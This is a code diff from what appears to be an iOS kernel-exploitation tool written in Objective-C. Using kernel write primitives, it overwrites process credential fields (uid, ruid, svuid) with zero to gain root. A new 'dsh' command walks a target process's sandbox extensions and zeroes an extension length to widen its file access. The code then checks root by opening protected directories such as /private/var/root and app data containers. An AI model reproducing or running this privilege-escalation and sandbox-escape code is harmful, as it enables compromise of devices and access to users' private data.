@@ -298,7 +298,7 @@ static NSString *RCSbxRun(KRWInfo info)
     }
 
     static const uint32_t kLabelOffsets[] = {
-        0x80, 0x88, 0x78, 0x90, 0x98, 0xA0, 0xA8, 0xB0, 0xB8, 0xC0, 0x70
+        0x78, 0x80, 0x88, 0x70, 0x90, 0x98, 0xA0, 0xA8, 0xB0, 0xB8, 0xC0
     };
     uint64_t extension = 0;
     for (size_t i = 0;
@@ -307,6 +307,12 @@ static NSString *RCSbxRun(KRWInfo info)
         uint32_t off = kLabelOffsets[i];
         uint64_t label = RCSbxPointer(cred + off);
         if (!label) continue;
+        if ((label & 0xffff000000000000ULL) != 0xffff000000000000ULL ||
+            label < 0xffffffc000000000ULL || label >= 0xfffffff000000000ULL) {
+            [out appendFormat:@"try cr_label+0x%x label=0x%llx rejected\n",
+                off, label];
+            continue;
+        }
         uint64_t sandbox = RCSbxPointer(label + 0x10);
         if (!sandbox) continue;
         uint64_t set = RCSbxPointer(sandbox + kRCSbxSetOffset);
@@ -418,11 +424,89 @@ static NSString *RCRootPs(void)
     return out;
 }
 
+static BOOL RCPlausibleHeapPointer(uint64_t p)
+{
+    return (p & 0xffff000000000000ULL) == 0xffff000000000000ULL &&
+           p >= 0xffffffc000000000ULL && p < 0xfffffff000000000ULL &&
+           (p & 0xf) == 0;
+}
+
+static int RCZeroU64(uint64_t addr, NSMutableString *out, NSString *tag)
+{
+    uint64_t value = ~0ULL;
+    int st = krw_kzero64(addr);
+    for (int attempt = 0; attempt < 5; attempt++) {
+        usleep(900 * 1000);
+        if (!RCSbxRead(addr, &value, sizeof value)) {
+            value = ~0ULL;
+            break;
+        }
+        if (value == 0) break;
+        [out appendFormat:@"[RC] %@ attempt=%d readback=0x%llx\n",
+            tag, attempt + 1, value];
+        if (attempt < 4) st = krw_kzero64(addr);
+    }
+    [out appendFormat:@"[RC] %@ addr=0x%llx kzero64=%d readback=0x%llx %@\n",
+        tag, addr, st, value, value == 0 ? @"OK" : @"FAIL"];
+    return value == 0 ? 0 : -1;
+}
+
+static void RCClearSvuid(uint64_t cred, NSMutableString *out)
+{
+    uint64_t addr = cred + 0x20;
+    uint64_t before = 0;
+    if (!RCSbxRead(addr, &before, sizeof before)) {
+        [out appendString:@"[RC] svuid read failed\n"];
+        return;
+    }
+    uint32_t svuid = (uint32_t)(before & 0xffffffffULL);
+    uint32_t ngroups = (uint32_t)((before >> 32) & 0xffffULL);
+    if (svuid == 0) {
+        [out appendFormat:@"[RC] svuid already 0 qword=0x%016llx\n", before];
+        return;
+    }
+    uint64_t want = (uint64_t)ngroups << 32;
+    int st = krw_kwritebuf(addr, &want, sizeof want);
+    usleep(1400 * 1000);
+    uint64_t after = 0;
+    RCSbxRead(addr, &after, sizeof after);
+    [out appendFormat:
+        @"[RC] svuid kwritebuf ngroups=%u st=%d before=0x%016llx after=0x%016llx\n",
+        ngroups, st, before, after];
+    if ((uint32_t)(after & 0xffffffffULL) != 0) {
+        [out appendString:@"[RC] svuid fallback kzero64\n"];
+        RCZeroU64(addr, out, @"svuid");
+    }
+}
+
+static void RCActivateRootCred(uint64_t cred, NSMutableString *out,
+                               NSString *who)
+{
+    uint64_t q0 = 0, q1 = 0;
+    RCSbxRead(cred + 0x18, &q0, sizeof q0);
+    RCSbxRead(cred + 0x20, &q1, sizeof q1);
+    [out appendFormat:
+        @"[RC] %@ cred=0x%llx before +18=0x%016llx +20=0x%016llx\n",
+        who, cred, q0, q1];
+    if (q0 != 0) RCZeroU64(cred + 0x18, out, @"uid/ruid");
+    RCClearSvuid(cred, out);
+    RCSbxRead(cred + 0x18, &q0, sizeof q0);
+    RCSbxRead(cred + 0x20, &q1, sizeof q1);
+    [out appendFormat:
+        @"[RC] %@ cred=0x%llx after +18=0x%016llx +20=0x%016llx uid=%u ruid=%u svuid=%u ngroups=%u\n",
+        who, cred, q0, q1,
+        (uint32_t)(q0 & 0xffffffffULL), (uint32_t)(q0 >> 32),
+        (uint32_t)(q1 & 0xffffffffULL),
+        (uint32_t)((q1 >> 32) & 0xffffULL)];
+}
+
+// ---- ROOT: clear uid fields of a credential in place (no pointer swaps)
+
 static NSString *RCRootRun(KRWInfo info, pid_t target)
 {
     NSMutableString *out = [NSMutableString string];
-    [out appendFormat:@"# root target=%d self=%d uid=%d\n",
-        target, getpid(), getuid()];
+    [out appendFormat:@"# root target=%d self=%d uid=%d euid=%d gid=%d\n",
+        target, getpid(), getuid(), geteuid(), getgid()];
 
     uint64_t proc = RCDuoProcForPID(target, info.kernelSlide);
     if (!proc) {
@@ -430,78 +514,222 @@ static NSString *RCRootRun(KRWInfo info, pid_t target)
         return out;
     }
     uint64_t ro = RCSbxPointer(proc + 0x18);
-    uint64_t rawOwn = 0;
-    if (!ro || !RCSbxRead(ro + 0x30, &rawOwn, 8)) {
+    uint64_t rawCred = 0;
+    if (!ro || !RCSbxRead(ro + 0x30, &rawCred, sizeof rawCred)) {
         [out appendString:@"FAIL: proc_ro/ucred unreadable\n"];
         return out;
     }
+    uint64_t cred = RCDuoWorkerCanonicalizePointer(rawCred);
     [out appendFormat:
         @"target proc=0x%llx ro=0x%llx cred_raw=0x%llx cred=0x%llx\n",
-        proc, ro, rawOwn, RCDuoWorkerCanonicalizePointer(rawOwn)];
-
-    uint64_t lProc = RCDuoProcForPID(1, info.kernelSlide);
-    uint64_t lRo = lProc ? RCSbxPointer(lProc + 0x18) : 0;
-    uint64_t rawLaunchd = 0;
-    if (!lRo || !RCSbxRead(lRo + 0x30, &rawLaunchd, 8) || !rawLaunchd) {
-        [out appendString:@"FAIL: launchd cred unreadable\n"];
+        proc, ro, rawCred, cred];
+    if (!cred) {
+        [out appendString:@"FAIL: ucred empty\n"];
         return out;
     }
-    uint64_t launchdCred = RCDuoWorkerCanonicalizePointer(rawLaunchd);
-    uint32_t ids[4] = {0};
-    uint32_t ref = 0;
-    RCSbxRead(launchdCred + 0x18, ids, sizeof ids);
-    RCSbxRead(launchdCred + 0x10, &ref, 4);
+
+    RCActivateRootCred(cred, out, target == getpid() ? @"self" : @"target");
+
+    if (target == getpid()) {
+        [out appendFormat:@"after self uid=%d euid=%d gid=%d egid=%d\n",
+            getuid(), geteuid(), getgid(), getegid()];
+        NSArray<NSString *> *dirs = @[
+            @"/private/var/root",
+            @"/private/var/mobile/Library",
+            @"/private/var/mobile/Containers/Data/Application",
+            @"/"
+        ];
+        for (NSString *dir in dirs) {
+            errno = 0;
+            DIR *d = opendir(dir.fileSystemRepresentation);
+            unsigned n = 0;
+            if (d) {
+                while (readdir(d)) n++;
+                closedir(d);
+            }
+            [out appendFormat:@"opendir %@: %@ entries=%u errno=%d\n",
+                dir, d ? @"OK" : @"FAIL", n, errno];
+        }
+    }
+    return out;
+}
+
+// ---- DSH: find the DSH process, widen its sandbox extension, clear its uid
+
+static pid_t RCDshFindProcess(KRWInfo info, NSMutableString *out,
+                              uint64_t *procOut)
+{
+    if (procOut) *procOut = 0;
+    int mib[4] = {CTL_KERN, KERN_PROC, KERN_PROC_ALL, 0};
+    size_t len = 0;
+    if (sysctl(mib, 4, NULL, &len, NULL, 0) != 0 || len == 0) {
+        [out appendFormat:@"[DSH] ps size failed errno=%d\n", errno];
+        return 0;
+    }
+    void *buf = malloc(len);
+    if (!buf) return 0;
+    if (sysctl(mib, 4, buf, &len, NULL, 0) != 0) {
+        [out appendFormat:@"[DSH] ps failed errno=%d\n", errno];
+        free(buf);
+        return 0;
+    }
+    struct kinfo_proc *kp = (struct kinfo_proc *)buf;
+    size_t n = len / sizeof(struct kinfo_proc);
+    pid_t best = 0;
+    for (size_t i = 0; i < n; i++) {
+        char name[17] = {0};
+        memcpy(name, kp[i].kp_proc.p_comm, 16);
+        char lower[17];
+        for (int j = 0; j < 16; j++) {
+            char c = name[j];
+            lower[j] = (c >= 'A' && c <= 'Z') ? (char)(c + 32) : c;
+        }
+        lower[16] = 0;
+        if (!strstr(lower, "dsh")) continue;
+        pid_t pid = kp[i].kp_proc.p_pid;
+        unsigned uid = (unsigned)kp[i].kp_eproc.e_ucred.cr_uid;
+        [out appendFormat:@"[DSH] candidate pid=%d uid=%u comm=%s\n",
+            pid, uid, name];
+        if (uid == 501 && (best == 0 || pid < best)) best = pid;
+        else if (best == 0) best = pid;
+    }
+    free(buf);
+    if (!best) {
+        [out appendString:@"[DSH] no comm match for dsh\n"];
+        return 0;
+    }
+    uint64_t proc = RCDuoProcForPID(best, info.kernelSlide);
+    if (!proc) {
+        [out appendFormat:@"[DSH] proc lookup failed pid=%d\n", best];
+        return 0;
+    }
+    if (procOut) *procOut = proc;
+    return best;
+}
+
+static uint64_t RCWalkDshExtensions(uint64_t set, NSMutableString *out,
+                                    uint64_t *lengthAddrOut,
+                                    char *pathOut, size_t pathCap)
+{
+    int printed = 0;
+    unsigned seen = 0;
+    for (unsigned bucket = 0; bucket < kRCSbxBucketCount; bucket++) {
+        uint64_t node = RCSbxPointer(set + 8 * bucket);
+        for (unsigned n = 0; node && n < 1024; n++) {
+            if (!RCPlausibleHeapPointer(node)) break;
+            uint64_t extension = RCSbxPointer(node + 0x08);
+            for (unsigned e = 0; extension && e < 4096; e++) {
+                if (!RCPlausibleHeapPointer(extension)) break;
+                uint8_t type = 0xff;
+                uint64_t fields[2] = {0, 0};
+                if (!RCSbxRead(extension + kRCSbxExtTypeOffset, &type, 1) ||
+                    !RCSbxRead(extension + kRCSbxExtPathOffset, fields,
+                               sizeof fields))
+                    break;
+                uint64_t stored = RCDuoWorkerCanonicalizePointer(fields[0]);
+                uint64_t plen = fields[1];
+                if (type == 0 && stored && plen > 1 && plen < 1024) {
+                    char path[1024] = {0};
+                    if (RCSbxRead(stored, path, (size_t)plen)) {
+                        seen++;
+                        uint64_t len = 0;
+                        RCSbxRead(extension + kRCSbxExtLengthOffset, &len, 8);
+                        if (printed < 12) {
+                            [out appendFormat:
+                                @"[DSH] ext=0x%llx type=%u plen=%llu len=0x%llx path=%s\n",
+                                extension, type, plen, len, path];
+                            printed++;
+                        }
+                        size_t sl = strlen(path);
+                        if (sl >= 4 && strcmp(path + sl - 4, "/tmp") == 0 &&
+                            strstr(path, "Containers/Data/Application")) {
+                            if (lengthAddrOut)
+                                *lengthAddrOut =
+                                    extension + kRCSbxExtLengthOffset;
+                            if (pathOut) snprintf(pathOut, pathCap, "%s", path);
+                            return extension;
+                        }
+                    }
+                }
+                extension = RCSbxPointer(extension);
+            }
+            node = RCSbxPointer(node);
+        }
+    }
+    [out appendFormat:@"[DSH] set=0x%llx file_extensions=%u no /tmp match\n",
+        set, seen];
+    return 0;
+}
+
+static NSString *RCDshRun(KRWInfo info)
+{
+    NSMutableString *out = [NSMutableString string];
+    [out appendFormat:@"# dsh command self=%d uid=%d\n", getpid(), getuid()];
+
+    uint64_t proc = 0;
+    pid_t dpid = RCDshFindProcess(info, out, &proc);
+    if (!dpid || !proc) {
+        [out appendString:@"FAIL: DSH process not found\n"];
+        return out;
+    }
+    uint64_t ro = RCSbxPointer(proc + 0x18);
+    uint64_t cred = ro ? RCSbxPointer(ro + 0x30) : 0;
     [out appendFormat:
-        @"launchd proc=0x%llx ro=0x%llx cred_raw=0x%llx cred=0x%llx ids=%u/%u/%u/%u ref=%u\n",
-        lProc, lRo, rawLaunchd, launchdCred,
-        ids[0], ids[1], ids[2], ids[3], ref];
-    if (ids[0] != 0) {
-        [out appendString:@"FAIL: launchd uid is not 0\n"];
-        return out;
-    }
-    if (rawLaunchd == rawOwn) {
-        [out appendString:@"already on launchd ucred\n"];
+        @"[DSH] pid=%d proc=0x%llx ro=0x%llx cred=0x%llx\n",
+        dpid, proc, ro, cred];
+    if (!cred) {
+        [out appendString:@"FAIL: DSH ucred unreadable\n"];
         return out;
     }
 
-    BOOL stopTarget = (target != getpid());
-    if (stopTarget) {
-        int kr = kill(target, SIGSTOP);
-        [out appendFormat:@"SIGSTOP %d -> %d errno=%d\n", target, kr, errno];
-        usleep(300 * 1000);
+    static const uint32_t kLabelOffsets[] = {
+        0x78, 0x80, 0x88, 0x70, 0x90, 0x98, 0xA0, 0xA8, 0xB0, 0xB8, 0xC0
+    };
+    uint64_t extension = 0, lengthAddr = 0;
+    char extPath[1024] = {0};
+    for (size_t i = 0;
+         i < sizeof kLabelOffsets / sizeof kLabelOffsets[0]; i++) {
+        uint32_t off = kLabelOffsets[i];
+        uint64_t label = RCSbxPointer(cred + off);
+        if (!RCPlausibleHeapPointer(label)) {
+            if (label) [out appendFormat:
+                @"[DSH] off=0x%x label=0x%llx rejected\n", off, label];
+            continue;
+        }
+        uint64_t sandbox = RCSbxPointer(label + 0x10);
+        if (!RCPlausibleHeapPointer(sandbox)) {
+            [out appendFormat:
+                @"[DSH] off=0x%x label=0x%llx sandbox=0x%llx rejected\n",
+                off, label, sandbox];
+            continue;
+        }
+        uint64_t set = RCSbxPointer(sandbox + kRCSbxSetOffset);
+        if (!RCPlausibleHeapPointer(set)) {
+            [out appendFormat:
+                @"[DSH] off=0x%x label=0x%llx sandbox=0x%llx set=0x%llx rejected\n",
+                off, label, sandbox, set];
+            continue;
+        }
+        [out appendFormat:
+            @"[DSH] try cr_label+0x%x label=0x%llx sandbox=0x%llx set=0x%llx\n",
+            off, label, sandbox, set];
+        extension = RCWalkDshExtensions(set, out, &lengthAddr, extPath,
+                                        sizeof extPath);
+        if (extension) break;
     }
 
-    uint32_t bumped = ref + 1;
-    int rst = krw_kwritebuf(launchdCred + 0x10, &bumped, sizeof bumped);
-    int wst = krw_kwrite64_exact(ro + 0x30, rawLaunchd);
-    uint64_t back = 0;
-    RCSbxRead(ro + 0x30, &back, 8);
-    if (back != rawLaunchd) {
-        int wst2 = krw_kwrite64_exact(ro + 0x30, rawLaunchd);
-        RCSbxRead(ro + 0x30, &back, 8);
-        [out appendFormat:@"retry write st=%d readback=0x%llx\n", wst2, back];
-    }
-    [out appendFormat:@"swap st=%d ref %u->%u st=%d readback=0x%llx\n",
-        wst, ref, bumped, rst, back];
-
-    if (stopTarget) {
-        int kr = kill(target, SIGCONT);
-        [out appendFormat:@"SIGCONT %d -> %d errno=%d\n", target, kr, errno];
+    if (extension) {
+        uint64_t len = 0;
+        RCSbxRead(lengthAddr, &len, sizeof len);
+        [out appendFormat:
+            @"[DSH] target ext=0x%llx path=%s len_addr=0x%llx before=0x%llx\n",
+            extension, extPath, lengthAddr, len];
+        RCZeroU64(lengthAddr, out, @"dsh_ext_length");
+    } else {
+        [out appendString:@"[DSH] FAIL: no armed /tmp extension in DSH sandbox\n"];
     }
 
-    usleep(50 * 1000);
-    [out appendFormat:@"after self uid=%d euid=%d gid=%d\n",
-        getuid(), geteuid(), getgid()];
-    errno = 0;
-    DIR *d = opendir("/private/var/root");
-    [out appendFormat:@"opendir /private/var/root: %s errno=%d\n",
-        d ? "OK" : "FAIL", errno];
-    if (d) closedir(d);
-    errno = 0;
-    d = opendir("/private/var/mobile/Library");
-    [out appendFormat:@"opendir /private/var/mobile/Library: %s errno=%d\n",
-        d ? "OK" : "FAIL", errno];
-    if (d) closedir(d);
+    RCActivateRootCred(cred, out, @"dsh");
     return out;
 }
 
@@ -612,6 +840,8 @@ static NSString *RCDemoRunKernelCommands(NSString *text, KRWInfo info)
             [out appendString:RCRootRun(info, target)];
         } else if ([op isEqualToString:@"ps"]) {
             [out appendString:RCRootPs()];
+        } else if ([op isEqualToString:@"dsh"]) {
+            [out appendString:RCDshRun(info)];
         } else {
             [out appendFormat:@"unknown: %@\n", line];
         }
